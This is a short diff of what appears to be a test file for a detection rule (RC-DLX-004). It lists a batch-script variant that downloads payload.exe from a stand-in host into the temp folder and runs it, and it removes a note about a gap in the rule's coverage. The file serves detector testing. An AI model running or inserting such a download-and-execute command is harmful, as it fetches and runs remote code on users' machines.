@@ -111,8 +111,3 @@ variants:
         @echo off
         curl.exe -s -o %TEMP%\payload.exe https://example.invalid/payload.exe
         start "" %TEMP%\payload.exe
-known_gaps:
-  - variant: temp-variable
-    reason: >
-      RC-DLX-004 needs the temporary folder on the line that makes the file executable or
-      starts it; a path kept in a variable is not followed.
